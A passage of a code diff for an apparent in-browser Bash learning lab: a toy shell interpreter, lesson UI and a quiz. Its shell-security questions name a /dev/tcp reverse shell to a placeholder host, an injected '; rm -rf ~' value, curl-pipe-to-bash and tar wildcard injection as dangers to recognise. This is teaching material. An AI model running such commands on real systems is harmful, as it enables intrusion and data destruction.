+  var res;
+  if(fn){ res=fn(rest,inp,this); } else { res={out:'',err:'bash: '+cmd+': command not found',code:127}; }
+  res.redir=t.redir;
+  return res;
+};
+Shell.prototype.runPipeline=function(line){
+  // split on | respecting quotes
+  var stages=[],cur='',q=null;
+  for(var i=0;i<line.length;i++){ var ch=line[i]; if(q){ cur+=ch; if(ch===q)q=null; continue; } if(ch==="'"||ch==='"'){q=ch;cur+=ch;continue;} if(ch==='|'){stages.push(cur);cur='';continue;} cur+=ch; }
+  stages.push(cur);
+  var inp='',res={out:'',code:0},errOut='';
+  for(var s=0;s<stages.length;s++){ res=this.runStage(stages[s],inp); if(res.err)errOut+=res.err+'\n'; // apply redirection on final stage
+    if(res.redir&&s===stages.length-1){ var abs=this.abspath(res.redir.file); var pr=this.parent(abs); if(pr.parent&&pr.parent.t==='d'){ if(res.redir.op==='>>'&&pr.parent.c[pr.name]&&pr.parent.c[pr.name].t==='f'){ pr.parent.c[pr.name].v+=res.out; } else { pr.parent.c[pr.name]={t:'f',v:res.out}; } } inp=''; res={out:'',code:res.code}; } else { inp=res.out; } }
+  this.last=res.code||0;
+  return {out:res.out,err:errOut,code:this.last};
+};
+
+/* ---- statement splitting + control structures ---- */
+function splitStatements(script){
+  var stmts=[],cur='',q=null,depth=0;
+  for(var i=0;i<script.length;i++){ var ch=script[i];
+    if(q){cur+=ch;if(ch===q)q=null;continue;}
+    if(ch==="'"||ch==='"'){q=ch;cur+=ch;continue;}
+    if(ch==='$'&&script[i+1]==='('){depth++;cur+=ch;continue;}
+    if(ch===')'&&depth>0){depth--;cur+=ch;continue;}
+    if((ch==='\n'||ch===';')&&depth===0){ if(cur.trim()!=='')stmts.push(cur.trim()); cur=''; continue; }
+    cur+=ch;
+  }
+  if(cur.trim()!=='')stmts.push(cur.trim());
+  return stmts;
+}
+Shell.prototype.runCapture=function(script){ var r=this.exec(script); return r.out; };
+Shell.prototype.exec=function(script){
+  var stmts=splitStatements(this.expandCmdSubstScript(script));
+  var out=this.execBlock(stmts,0,stmts.length);
+  return {out:out.text,code:this.last};
+};
+Shell.prototype.expandCmdSubstScript=function(s){ return s; }; // cmd subst handled per-line in runLine
+Shell.prototype.execBlock=function(stmts,start,end){
+  var text=''; var i=start;
+  while(i<end){
+    var s=stmts[i]; var first=s.split(/\s+/)[0];
+    if(first==='for'){ var m=s.match(/^for\s+([A-Za-z_][A-Za-z0-9_]*)\s+in\s+(.*)$/); var vn=m?m[1]:'x'; var words=m?this.expandVars(this.expandCmdSubstLine(m[2])).split(/\s+/).filter(Boolean):[]; var close=this.findClose(stmts,i,'for','done'); var body=this.stripDoDone(stmts,i,close); for(var w=0;w<words.length;w++){ this.vars[vn]=words[w]; text+=this.execBlock(body.arr,0,body.arr.length).text; } i=close+1; continue; }
+    if(first==='while'){ var closeW=this.findClose(stmts,i,'while','done'); var cond=s.replace(/^while\s+/,''); var bodyW=this.stripDoDone(stmts,i,closeW); var guard=0; while(guard++<1000){ var cr=this.runLine(cond); if((this.last||0)!==0)break; text+=this.execBlock(bodyW.arr,0,bodyW.arr.length).text; } i=closeW+1; continue; }
+    if(first==='if'){ var closeI=this.findClose(stmts,i,'if','fi'); var seg=stmts.slice(i,closeI+1); var r=this.execIf(seg); text+=r; i=closeI+1; continue; }
+    if(first==='do'||first==='done'||first==='then'||first==='fi'||first==='else'||first==='elif'){ i++; continue; }
+    // normal statement (may contain && ||)
+    text+=this.runLine(s); i++;
+  }
+  return {text:text};
+};
+Shell.prototype.findClose=function(stmts,start,openKw,closeKw){ var depth=0; for(var i=start;i<stmts.length;i++){ var f=stmts[i].split(/\s+/)[0]; if(f===openKw||(openKw==='for'&&(f==='while'))||(openKw==='while'&&f==='for')) {} if(f==='for'||f==='while'||f==='if')depth++; if(f==='done'||f==='fi'){depth--; if(depth===0)return i;} } return stmts.length-1; };
+Shell.prototype.stripDoDone=function(stmts,start,close){ // body statements between 'do' and 'done'
+  var arr=[]; for(var i=start;i<=close;i++){ var s=stmts[i]; if(i===start){ var idx=s.indexOf(' do'); if(/\bdo$/.test(s)){continue;} // 'do' may be its own stmt next
+      } var f=s.split(/\s+/)[0]; if(f==='for'&&i===start)continue; if(f==='do'){ var rest=s.replace(/^do\s*/,''); if(rest)arr.push(rest); continue;} if(f==='done')continue; if(i===start)continue; arr.push(s); }
+  return {arr:arr};
+};
+Shell.prototype.execIf=function(seg){
+  // seg: if COND ; ... ; (elif COND; then; ...)* ; else ...; fi
+  var text=''; var i=0; var branches=[]; // {cond, body:[]}
+  var cond=seg[0].replace(/^if\s+/,''); var curBody=[]; var curCond=cond; var inThen=false; var elseBody=null;
+  for(i=1;i<seg.length;i++){ var s=seg[i]; var f=s.split(/\s+/)[0];
+    if(f==='then'){ inThen=true; var rest=s.replace(/^then\s*/,''); if(rest)curBody.push(rest); continue; }
+    if(f==='elif'){ branches.push({cond:curCond,body:curBody}); curCond=s.replace(/^elif\s+/,''); curBody=[]; inThen=false; continue; }
+    if(f==='else'){ branches.push({cond:curCond,body:curBody}); elseBody=[]; var r2=s.replace(/^else\s*/,''); if(r2)elseBody.push(r2); continue; }
+    if(f==='fi'){ if(elseBody===null)branches.push({cond:curCond,body:curBody}); break; }
+    if(elseBody!==null)elseBody.push(s); else curBody.push(s);
+  }
+  for(var b=0;b<branches.length;b++){ this.runLine(branches[b].cond); if((this.last||0)===0){ return this.execBlock(branches[b].body,0,branches[b].body.length).text; } }
+  if(elseBody)return this.execBlock(elseBody,0,elseBody.length).text;
+  return text;
+};
+Shell.prototype.expandCmdSubstLine=function(line){ return this.expandCmdSubst(line); };
+Shell.prototype.runLine=function(line){
+  // handle && and || and command substitution
+  line=this.expandCmdSubst(line.trim());
+  if(line===''||line[0]==='#')return '';
+  // split on && / || respecting quotes
+  var parts=[],ops=[],cur='',q=null;
+  for(var i=0;i<line.length;i++){ var ch=line[i]; if(q){cur+=ch;if(ch===q)q=null;continue;} if(ch==="'"||ch==='"'){q=ch;cur+=ch;continue;} if((ch==='&'&&line[i+1]==='&')||(ch==='|'&&line[i+1]==='|')){ parts.push(cur); ops.push(line.substr(i,2)); cur=''; i++; continue; } cur+=ch; }
+  parts.push(cur);
+  var out='',prevCode=0;
+  for(var p=0;p<parts.length;p++){ if(p>0){ if(ops[p-1]==='&&'&&prevCode!==0)continue; if(ops[p-1]==='||'&&prevCode===0)continue; } var r=this.runPipeline(parts[p].trim()); out+=r.out+(r.err||''); prevCode=r.code; }
+  return out;
+};
+
+
+/* ============ UI layer ============ */
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+function escA(s){return esc(s).replace(/"/g,'&quot;');}
+var KW=/\b(if|then|elif|else|fi|for|while|do|done|in|case|esac|function|return|exit|local|read|set|echo|cd|ls|cat|grep|sort|uniq|wc|head|tail|cut|tr|sed|rev|export|mkdir|touch|rm|cp|mv|chmod|pwd|whoami|seq|test|basename|dirname|env)\b/g;
+function hlWords(s){return esc(s).replace(KW,'<span class="tok-key">$1</span>');}
+function hl(code){
+  var re=/(#[^\n]*)|("(?:\\.|[^"\\])*"|'[^']*')|(\$\{?[A-Za-z_?][\w]*\}?)|(\b\d+\b)/g;
+  var out='',last=0,m;
+  while((m=re.exec(code))){
+    out+=hlWords(code.slice(last,m.index));
+    if(m[1])out+='<span class="tok-com">'+esc(m[1])+'</span>';
+    else if(m[2])out+='<span class="tok-str">'+esc(m[2])+'</span>';
+    else if(m[3])out+='<span class="tok-num">'+esc(m[3])+'</span>';
+    else if(m[4])out+='<span class="tok-num">'+esc(m[4])+'</span>';
+    last=re.lastIndex;
+  }
+  out+=hlWords(code.slice(last));
+  return out;
+}
+function codeblock(code,title){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'bash')+'</span><div class="spacer" style="flex:1"></div>'
+    +'<button class="btn sm" onclick="sendToTerminal(this)" data-code="'+escA(code)+'">► Run in terminal</button></div>'
+    +'<pre>'+hl(code)+'</pre></div>';
+}
+function staticblock(code,title,label){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'bash')+'</span><div class="spacer" style="flex:1"></div><span style="color:#b98;font-size:11px">'+(label||'illustrative · real shell')+'</span></div><pre>'+hl(code)+'</pre></div>';
+}
+
+/* ---------- terminal REPL ---------- */
+var replShell=new Shell();
+var hist=[],hpos=-1;
+function promptStr(){ var cwd=replShell.cwd,home=replShell.env.HOME; if(cwd===home)cwd='~'; else if(cwd.indexOf(home+'/')===0)cwd='~'+cwd.slice(home.length); return replShell.env.USER+'@'+replShell.env.HOSTNAME+':'+cwd+'$'; }
+function updatePrompt(){ document.getElementById('liveprompt').textContent=promptStr(); }
+function termEcho(cmd){ var log=document.getElementById('termlog'); log.innerHTML+='<div class="tline"><span class="tprompt">'+esc(promptStr())+'</span> '+esc(cmd)+'</div>'; }
+function termOut(text){ var log=document.getElementById('termlog'); if(text.indexOf('\u000c')>=0){ log.innerHTML=''; return; } if(text.replace(/\n$/,'')==='')return; log.innerHTML+='<div class="tout">'+esc(text.replace(/\n$/,''))+'</div>'; }
+function runTermCmd(cmd){ termEcho(cmd); if(cmd.trim()==='clear'){ document.getElementById('termlog').innerHTML=''; updatePrompt(); return; } var r=replShell.exec(cmd); if(r.out)termOut(r.out); updatePrompt(); var log=document.getElementById('termlog'); log.scrollTop=log.scrollHeight; }
+function sendToTerminal(btn){ openTerm(); runTermCmd(btn.getAttribute('data-code')); }
+function resetTerm(){ replShell=new Shell(); document.getElementById('termlog').innerHTML='<div class="tout">Fresh shell. Home: /home/gmi — files: notes.txt, targets.txt, scan.sh, logs/auth.log. Try <b>ls</b>, <b>cat notes.txt</b>, or a pipeline.</div>'; updatePrompt(); }
+function openTerm(){ document.getElementById('termpanel').classList.add('open');document.body.classList.add('term-open');if(window.innerWidth<=1100)document.getElementById('termbackdrop').classList.add('show');var i=document.getElementById('cmdline');if(i)i.focus(); }
+function closeTerm(){ document.getElementById('termpanel').classList.remove('open');document.body.classList.remove('term-open');document.getElementById('termbackdrop').classList.remove('show'); }
+
+/* ---------- render ---------- */
+var CUR=0;
+function renderSide(){
+  var el=document.getElementById('side');var h='';var part=null,mod=null;
+  LESSONS.forEach(function(L,i){
+    if(L.part!==part){part=L.part;h+='<div class="part">'+esc(part)+'</div>';mod=null;}
+    if(L.module!==mod){mod=L.module;h+='<div class="mod">'+esc(mod)+'</div>';}
+    var done=isDone(i)?' done':'';var active=i===CUR?' active':'';
+    h+='<a class="lesson'+done+active+'" onclick="go('+i+')"><span class="tick"'+(L.ref?' style="border:0;font-size:12px"':'')+'>'+(L.ref?'📘':(isDone(i)?'✓':''))+'</span>'+esc(L.title)+'</a>';
+  });
+  el.innerHTML=h;
+}
+function renderLesson(){
+  var L=LESSONS[CUR];
+  var h='<div class="lesson-head"><div class="crumb">'+esc(L.part)+' · '+esc(L.module)+'</div><h1>'+esc(L.title)+'</h1></div>';
+  h+='<div class="lesson-body">'+L.body+'</div>';
+  if(L.exercise){
+    var ex=L.exercise;
+    h+='<div class="exercise"><h3>✎ Your turn</h3><p>'+ex.prompt+'</p>'
+      +'<textarea id="exin" spellcheck="false">'+esc(ex.starter||'')+'</textarea>'
+      +'<div class="row"><button class="btn primary sm" onclick="checkExercise()">Check answer</button>'
+      +'<button class="btn sm" onclick="runExercise()">Just run it</button>'
+      +(ex.hint?'<button class="btn sm" onclick="document.getElementById(\'hint\').classList.toggle(\'hidden\')">Hint</button>':'')
+      +'<button class="btn sm" onclick="document.getElementById(\'exin\').value=this.getAttribute(\'data-s\');" data-s="'+escA(ex.solution)+'">Reveal solution</button>'
+      +'<span class="verdict" id="exverdict"></span></div>'
+      +(ex.hint?'<div id="hint" class="note hidden" style="margin-top:10px">'+ex.hint+'</div>':'')
+      +'<div class="exout" id="exout"></div></div>';
+  }
+  var isLast=CUR===LESSONS.length-1;
+  var nextBtn=isLast?'':'<button class="btn" onclick="go('+(CUR+1)+')">Next →</button>';
+  var navRight='';
+  if(L.ref||L.exercise||L.id==='quiz'){navRight=nextBtn;}
+  else{navRight=(isDone(CUR)?'<button class="btn" disabled>✓ Completed</button>':'<button class="btn primary" onclick="markRead()">Mark as done ✓</button>')+(nextBtn?' '+nextBtn:'');}
+  h+='<div class="lesson-nav"><button class="btn" onclick="go('+(CUR-1)+')" '+(CUR===0?'disabled':'')+'>← Previous</button><div style="display:flex;gap:8px;align-items:center">'+navRight+'</div></div>';
+  document.getElementById('content').innerHTML=h;
+  document.getElementById('content').scrollTop=0;
+  if(L.onRender)L.onRender();
+}
+function go(i){if(i<0||i>=LESSONS.length)return;CUR=i;renderSide();renderLesson();if(window.innerWidth<=900)document.querySelector('nav.side').classList.remove('open');}
+function markRead(){setDone(CUR);renderLesson();}
+
+/* ---------- exercise (fresh shell each run) ---------- */
+function norm(s){return (s||'').replace(/\s+$/,'');}
+function runExercise(){ var r=new Shell().exec(document.getElementById('exin').value); document.getElementById('exout').textContent=r.out||'(no output)'; }
+function checkExercise(){
+  var ex=LESSONS[CUR].exercise,code=document.getElementById('exin').value;
+  if(!code.trim())return;
+  var got=new Shell().exec(code).out, want=new Shell().exec(ex.solution).out;
+  document.getElementById('exout').textContent=got||'(no output)';
+  var v=document.getElementById('exverdict');
+  if(norm(got)===norm(want)){v.className='verdict ok';v.textContent='✓ correct!';setDone(CUR);renderSide();updateProgress();}
+  else{v.className='verdict no';v.textContent='✗ not quite — output doesn\'t match yet.';}
+}
+
+/* ---------- progress / theme ---------- */
+var doneSet=new Set();
+function loadDone(){try{doneSet=new Set(JSON.parse(localStorage.getItem('bashlab_done')||'[]'));}catch(e){doneSet=new Set();}}
+function saveDone(){try{localStorage.setItem('bashlab_done',JSON.stringify(Array.from(doneSet)));}catch(e){}}
+function isDone(i){return doneSet.has(LESSONS[i].id);}
+function setDone(i){doneSet.add(LESSONS[i].id);saveDone();updateProgress();renderSide();}
+function updateProgress(){var total=LESSONS.filter(function(l){return !l.ref;}).length;var p=Math.round(100*doneSet.size/Math.max(1,total));document.getElementById('progfill').style.width=p+'%';document.getElementById('progtxt').textContent=p+'%';}
+document.getElementById('themebtn').onclick=function(){var r=document.documentElement;var cur=r.getAttribute('data-theme');var next=cur==='dark'?'light':(cur==='light'?'dark':'dark');r.setAttribute('data-theme',next);try{localStorage.setItem('bashlab_theme',next);}catch(e){}};
+try{var _t=localStorage.getItem('bashlab_theme');if(_t)document.documentElement.setAttribute('data-theme',_t);}catch(e){}
+
+/* ===================== QUIZ ===================== */
+var QUIZ=[
+ {s:"F",d:"Easy",q:"Which command prints text to the terminal?",o:["print","echo","say","out"],c:"echo",e:"echo writes its arguments to standard output."},
+ {s:"F",d:"Easy",q:"Which prints the current directory?",o:["cwd","pwd","dir","path"],c:"pwd",e:"pwd = print working directory."},
+ {s:"F",d:"Easy",q:"Which lists directory contents?",o:["ls","list","show","dir"],c:"ls",e:"ls lists files; -l for long, -a for hidden."},
+ {s:"F",d:"Easy",q:"How do you reference a variable named NAME?",o:["NAME","$NAME","&NAME","@NAME"],c:"$NAME",e:"$NAME (or ${NAME}) expands the variable's value."},
+ {s:"F",d:"Easy",q:"The symbol that pipes one command's output into another is...",o:[">","|","&","::"],c:"|",e:"The pipe | sends stdout of the left command to stdin of the right."},
+ {s:"F",d:"Easy",q:"Which writes output to a file, overwriting it?",o:["<",">>",">","|"],c:">",e:"> redirects stdout to a file; >> appends."},
+ {s:"F",d:"Medium",q:"What does 'grep -c pattern file' print?",o:["the matching lines","the count of matching lines","the file size","nothing"],c:"the count of matching lines",e:"-c counts matches instead of printing them."},
+ {s:"F",d:"Medium",q:"'sort file | uniq' requires sort first because uniq...",o:["is case-sensitive","only removes ADJACENT duplicates","needs numbers","is faster"],c:"only removes ADJACENT duplicates",e:"Sort groups equal lines so uniq can collapse them."},
+ {s:"F",d:"Medium",q:"$(command) does what?",o:["defines a function","substitutes the command's output","runs it in background","comments it out"],c:"substitutes the command's output","e":"Command substitution; backticks `cmd` do the same."},
+ {s:"F",d:"Medium",q:"'wc -l' counts...",o:["words","characters","lines","files"],c:"lines",e:"-l lines, -w words, -c bytes."},
+ {s:"F",d:"Medium",q:"A for loop header looks like...",o:["for i in 1 2 3; do ... done","for(i=0;i<3;i++)","loop i in 1..3","foreach i { }"],c:"for i in 1 2 3; do ... done",e:"Bash iterates over a word list between do and done."},
+ {s:"F",d:"Medium",q:"The exit status of the last command is in...",o:["$!","$?","$#","$0"],c:"$?",e:"$? is 0 on success, non-zero on failure."},
+ {s:"F",d:"Hard",q:"cmd1 && cmd2 runs cmd2 only if cmd1...",o:["fails","succeeds (exit 0)","prints output","is a builtin"],c:"succeeds (exit 0)",e:"&& chains on success; || runs the next on failure."},
+ {s:"F",d:"Hard",q:"In '[ \"$x\" -gt 5 ]', the -gt is...",o:["string equals","greater-than for integers","a glob","a file test"],c:"greater-than for integers",e:"Numeric comparison; use = / != for strings."},
+ {s:"F",d:"Hard",q:"The shebang '#!/bin/bash' tells the system...",o:["to comment the file","which interpreter runs the script","the file is binary","to ignore errors"],c:"which interpreter runs the script",e:"It must be the very first line of the script."},
+ {s:"F",d:"Hard",q:"'cat f | wc -l' vs 'wc -l f' — the difference is...",o:["different counts","the pipe is a useless use of cat; wc can read the file directly","wc needs a pipe","none, but cat is required"],c:"the pipe is a useless use of cat; wc can read the file directly",e:"Prefer 'wc -l f' — no extra process."},
+ {s:"F",d:"Impossible",q:"Why can 'rm -rf $DIR/' be catastrophic if DIR is empty/unset?",o:["it is slow","it expands to 'rm -rf /' and targets the root","it prints an error only","nothing happens"],c:"it expands to 'rm -rf /' and targets the root",e:"Always quote and guard: [ -n \"$DIR\" ] before destructive commands."},
+ {s:"F",d:"Impossible",q:"'set -euo pipefail' at the top of a script makes it...",o:["faster","exit on errors, unset vars, and failed pipeline stages","silent","run as root"],c:"exit on errors, unset vars, and failed pipeline stages",e:"A standard safety preamble for robust scripts."},
+ {s:"S",d:"Easy",q:"Running 'eval \"$userInput\"' is dangerous because it...",o:["is slow","executes arbitrary commands from the input","needs sudo","prints twice"],c:"executes arbitrary commands from the input",e:"eval runs the string as shell code — avoid it on untrusted input."},
+ {s:"S",d:"Easy",q:"Why quote variables as \"$var\" rather than $var?",o:["it is faster","to prevent word-splitting and glob expansion","it is required syntax","to make them global"],c:"to prevent word-splitting and glob expansion",e:"Unquoted expansions split on spaces and expand *, causing bugs and injection."},
+ {s:"S",d:"Easy",q:"A script downloaded and run as 'curl url | bash' is risky because...",o:["curl is slow","you execute unverified remote code with your privileges","bash is old","it needs root"],c:"you execute unverified remote code with your privileges",e:"Inspect scripts before piping them to a shell."},
+ {s:"S",d:"Medium",q:"Building a command with user input like 'ping $host' lets an attacker inject via...",o:["a long hostname","'; rm -rf ~' or $(...) in host","uppercase letters","a trailing slash"],c:"'; rm -rf ~' or $(...) in host",e:"Validate/allowlist input; never interpolate untrusted data into a command line."},
+ {s:"S",d:"Medium",q:"A safer way to handle filenames with spaces/newlines in a loop is...",o:["for f in $(ls)","while IFS= read -r f; do ...; done","for f in *.txt (unquoted)","ls | bash"],c:"while IFS= read -r f; do ...; done",e:"Parsing ls is fragile; read -r with IFS handles odd names."},
+ {s:"S",d:"Medium",q:"Why avoid 'for f in $(ls)'?",o:["ls is deprecated","word-splitting breaks on spaces/newlines in names","it is slower","it needs sudo"],c:"word-splitting breaks on spaces/newlines in names",e:"Use a glob (for f in *) or find -print0 | xargs -0 instead."},
+ {s:"S",d:"Hard",q:"Creating a temp file with a predictable name (/tmp/app.tmp) risks...",o:["disk full","symlink/race attacks","slow I/O","nothing"],c:"symlink/race attacks",e:"Use mktemp to get a secure, unique temp file."},
+ {s:"S",d:"Hard",q:"A world-writable script in your PATH is dangerous because...",o:["it is slow","anyone can modify it and you'll execute their code","it can't run","it uses more memory"],c:"anyone can modify it and you'll execute their code",e:"Keep scripts owned by you with tight permissions (e.g. 755, not 777)."},
+ {s:"S",d:"Impossible",q:"Putting '.' (current dir) in your PATH is risky because...",o:["it is slow","a malicious 'ls' or 'ps' in a directory you cd into could run instead of the real one","paths get long","it breaks tab-completion"],c:"a malicious 'ls' or 'ps' in a directory you cd into could run instead of the real one",e:"Never put . in PATH; call local scripts explicitly as ./script."},
+ {s:"S",d:"Impossible",q:"'IFS' manipulation can be abused to...",o:["speed up loops","change how the shell splits words, enabling injection/parsing tricks","encrypt data","disable globbing only"],c:"change how the shell splits words, enabling injection/parsing tricks",e:"Reset IFS and quote expansions in security-sensitive scripts."},
+ {s:"F",d:"Medium",q:"In a bash function, which variable holds the first argument?",o:["$0","$1","$@","$#"],c:"$1",e:"$1 is the first arg; $@ is all args, $# the count."},
+ {s:"F",d:"Hard",q:"Why quote \"${arr[@]}\" when expanding an array?",o:["it runs faster","to prevent word-splitting of each element","arrays need quotes to exist","to sort it"],c:"to prevent word-splitting of each element",e:"Unquoted, elements split on whitespace — a bug and injection source."},
+ {s:"S",d:"Medium",q:"A SUID root binary that can spawn a shell is dangerous because...",o:["it uses more memory","it runs as root for any user — privilege escalation","it's slower","it can't be deleted"],c:"it runs as root for any user — privilege escalation",e:"SUID runs with the owner's privileges; GTFOBins catalogs breakouts."},
+ {s:"S",d:"Hard",q:"bash -i >& /dev/tcp/IP/PORT 0>&1 is a...",o:["backup script","reverse shell (target connects back to attacker)","bind shell","cron job"],c:"reverse shell (target connects back to attacker)",e:"It redirects an interactive shell over an outbound TCP connection."},
+ {s:"S",d:"Impossible",q:"A root cron job running 'tar czf bak.tgz *' in a writable dir is exploitable via...",o:["a buffer overflow","wildcard injection (files named like tar options)","SQL injection","a race on /tmp only"],c:"wildcard injection (files named like tar options)",e:"Crafted filenames become --checkpoint-action=exec=... and run as root."}
+];
+var SECNAME={F:"Bash Foundations",S:"Shell Security"};
+var DCOLOR={Easy:"var(--good)",Medium:"var(--accent2)",Hard:"var(--warn)",Impossible:"var(--bad)"};
+var TIERS=[["F","Easy"],["F","Medium"],["F","Hard"],["F","Impossible"],["S","Easy"],["S","Medium"],["S","Hard"],["S","Impossible"]];
+var QSEQ=[],QI=0,QFIRST=0,QTRIED=false;
+function qshuffle(a){for(var i=a.length-1;i>0;i--){var j=Math.floor(Math.random()*(i+1));var t=a[i];a[i]=a[j];a[j]=t;}return a;}
+function buildQuizSeq(){QSEQ=[];TIERS.forEach(function(t){var g=QUIZ.filter(function(q){return q.s===t[0]&&q.d===t[1];});qshuffle(g);g.forEach(function(q){QSEQ.push(q);});});QI=0;QFIRST=0;}
+function renderQuizStep(){
+  var host=document.getElementById("quizbox");if(!host)return;
+  if(QI>=QSEQ.length){
+    var pct=Math.round(100*QFIRST/QSEQ.length);
+    host.innerHTML='<div class="note" style="text-align:center;font-size:16px"><div style="font-size:40px">\u{1F3C6}</div><b>Complete — all '+QSEQ.length+' questions solved.</b><br>First-try correct: <b>'+QFIRST+' / '+QSEQ.length+' ('+pct+'%)</b><br><small style="color:var(--muted)">'+(pct>=80?"Excellent command of Bash.":pct>=60?"Strong — review the few that tripped you.":"Good persistence — revisit the lessons and run it again.")+'</small><div style="margin-top:14px"><button class="btn primary" onclick="buildQuizSeq();renderQuizStep();">↺ Restart quiz</button></div></div>';
+    setDone(CUR);renderSide();return;
+  }
+  var q=QSEQ[QI];QTRIED=false;
+  var opts=qshuffle(q.o.slice());
+  var pct=Math.round(100*QI/QSEQ.length);
+  host.innerHTML=
+    '<div style="display:flex;align-items:center;gap:10px;margin-bottom:8px;flex-wrap:wrap"><small style="color:var(--muted);font-weight:700">Question '+(QI+1)+' of '+QSEQ.length+'</small>'
+    +'<span class="chip" style="font-size:11px;border:1px solid '+DCOLOR[q.d]+';border-radius:20px;padding:3px 10px"><b style="color:'+DCOLOR[q.d]+'">'+SECNAME[q.s]+'</b> &middot; <span style="color:'+DCOLOR[q.d]+'">'+q.d+'</span></span></div>'
+    +'<div class="progressbar" style="margin-bottom:18px"><span style="width:'+pct+'%"></span></div>'
+    +'<div class="exercise"><div style="font-size:16px;font-weight:600;margin-bottom:14px">'+esc(q.q)+'</div>'
+    +'<div id="qopts">'+opts.map(function(o){return '<button class="btn qopt" style="display:block;width:100%;text-align:left;margin:7px 0;padding:11px 14px" onclick="answerQuiz(this)" data-v="'+escA(o)+'">'+esc(o)+'</button>';}).join("")
+    +'</div><div id="qfeedback" style="margin-top:12px;min-height:20px"></div><div id="qnext" style="margin-top:12px"></div></div>';
+}
+function answerQuiz(btn){
+  var q=QSEQ[QI],chosen=btn.getAttribute("data-v"),fb=document.getElementById("qfeedback");
+  if(chosen===q.c){
+    btn.style.borderColor="var(--good)";btn.style.background="color-mix(in srgb,var(--good) 15%,transparent)";
+    if(!QTRIED)QFIRST++;
+    var bs=document.querySelectorAll("#qopts button");for(var i=0;i<bs.length;i++)bs[i].disabled=true;
+    fb.innerHTML='<span class="verdict ok">✓ Correct'+(QTRIED?"":" — first try!")+'</span> '+esc(q.e);
+    document.getElementById("qnext").innerHTML='<button class="btn primary" onclick="QI++;renderQuizStep();">'+(QI===QSEQ.length-1?"Finish ✓":"Next question →")+'</button>';
+  }else{
+    QTRIED=true;btn.style.borderColor="var(--bad)";btn.style.background="color-mix(in srgb,var(--bad) 12%,transparent)";btn.disabled=true;
+    fb.innerHTML='<span class="verdict no">✗ Not quite — try another answer.</span>';
+  }
+}
+
+/* ===================== LESSONS ===================== */
+var LESSONS=[
+{id:'intro',part:'Part 1 — The shell',module:'Getting started',title:'What is Bash?',
+ body:`<p><b>Bash</b> is the command-line shell that runs Linux systems, servers, containers, and nearly every security tool. You type commands; it runs programs and prints output. This lab runs a <b>real shell interpreter</b> in your browser — commands, pipes, variables, loops, and a virtual filesystem.</p>
+ <p>Open the <b>Terminal</b> (right edge) and type a command, or run the example:</p>`
+ +codeblock(`echo "Hello from the shell"`)
+ +`<div class="note"><b>Your sandbox:</b> a home directory <code>/home/gmi</code> with <code>notes.txt</code>, <code>targets.txt</code>, <code>scan.sh</code>, and <code>logs/auth.log</code>. Type <code>ls</code> to see them. <b>Reset</b> restores everything.</div>`,
+ exercise:{prompt:`Use <code>echo</code> to print the text <code>shell power</code>.`,starter:`echo `,solution:`echo shell power`,hint:`<code>echo shell power</code>`}},
+
+{id:'fs',part:'Part 1 — The shell',module:'Navigation',title:'Navigating the filesystem',
+ body:`<p>Three commands orient you: <code>pwd</code> (where am I), <code>ls</code> (what's here), <code>cd</code> (go somewhere).</p>`
+ +codeblock(`pwd\nls\ncd logs\npwd\nls`)
+ +`<div class="note"><b>Paths:</b> <code>.</code> is here, <code>..</code> is the parent, <code>~</code> is your home, <code>/</code> is the root. <code>cd</code> with no argument returns home.</div>`,
+ exercise:{prompt:`Print the current working directory.`,starter:``,solution:`pwd`,hint:`The command is <code>pwd</code>.`}},
+
+{id:'files',part:'Part 1 — The shell',module:'Files',title:'Reading & making files',
+ body:`<p><code>cat</code> prints a file, <code>touch</code> creates an empty one, <code>mkdir</code> makes a directory, <code>rm</code> deletes.</p>`
+ +codeblock(`cat notes.txt`)
+ +codeblock(`mkdir recon\ntouch recon/hosts.txt\nls recon`)
+ +`<div class="note warn"><b>Careful with <code>rm</code>:</b> there's no trash can. <code>rm -r</code> removes directories; <code>rm -rf</code> forces it with no prompt. Double-check the path first.</div>`,
+ exercise:{prompt:`Show the contents of <code>notes.txt</code>.`,starter:``,solution:`cat notes.txt`,hint:`<code>cat notes.txt</code>`}},
+
+{id:'vars',part:'Part 1 — The shell',module:'Variables',title:'Variables',
+ body:`<p>Assign with <code>NAME=value</code> (<b>no spaces</b> around <code>=</code>). Reference with <code>$NAME</code> or <code>\${NAME}</code>.</p>`
+ +codeblock(`TARGET=10.0.0.5\nPORT=443\necho "Scanning $TARGET on port $PORT"`)
+ +`<div class="note warn"><b>No spaces:</b> <code>NAME = value</code> is wrong — bash reads <code>NAME</code> as a command. It must be <code>NAME=value</code>.</div>`,
+ exercise:{prompt:`Set a variable <code>HOST</code> to <code>router</code>, then echo <code>$HOST</code>.`,starter:`HOST=\n`,solution:`HOST=router\necho $HOST`,hint:`<code>HOST=router</code> then <code>echo $HOST</code>.`}},
+
+{id:'quoting',part:'Part 1 — The shell',module:'Variables',title:'Quoting',
+ body:`<p>Quotes control expansion. <b>Double quotes</b> expand variables; <b>single quotes</b> are fully literal.</p>`
+ +codeblock(`USER_INPUT=hello\necho "double: $USER_INPUT"\necho 'single: $USER_INPUT'`)
+ +`<div class="note"><b>Rule of thumb:</b> quote your variables as <code>"$var"</code> almost always — it prevents word-splitting and glob surprises (a security habit we'll return to).</div>`,
+ exercise:{prompt:`Using single quotes, echo the literal text <code>$PATH</code> (the dollar sign should NOT expand).`,starter:`echo `,solution:`echo '$PATH'`,hint:`Single quotes keep it literal: <code>echo '$PATH'</code>.`}},
+
+{id:'pipes',part:'Part 2 — Pipes & text',module:'Composition',title:'Pipes',
+ body:`<p>The pipe <code>|</code> feeds one command's output into the next — the heart of the Unix philosophy: small tools, composed.</p>`
+ +codeblock(`cat targets.txt | sort | uniq`)
+ +codeblock(`cat notes.txt | wc -l`)
+ +`<div class="note"><b>Think in streams:</b> each stage transforms text and passes it on. Chain as many as you like.</div>`,
+ exercise:{prompt:`Count the number of lines in <code>notes.txt</code> by piping <code>cat</code> into <code>wc -l</code>.`,starter:``,solution:`cat notes.txt | wc -l`,hint:`<code>cat notes.txt | wc -l</code>`}},
+
+{id:'redir',part:'Part 2 — Pipes & text',module:'Composition',title:'Redirection',
+ body:`<p><code>&gt;</code> sends output to a file (overwrite); <code>&gt;&gt;</code> appends.</p>`
+ +codeblock(`echo "first line" > out.txt\necho "second line" >> out.txt\ncat out.txt`)
+ +`<div class="note warn"><b><code>&gt;</code> overwrites</b> without warning. Use <code>&gt;&gt;</code> when you mean to add to a file.</div>`,
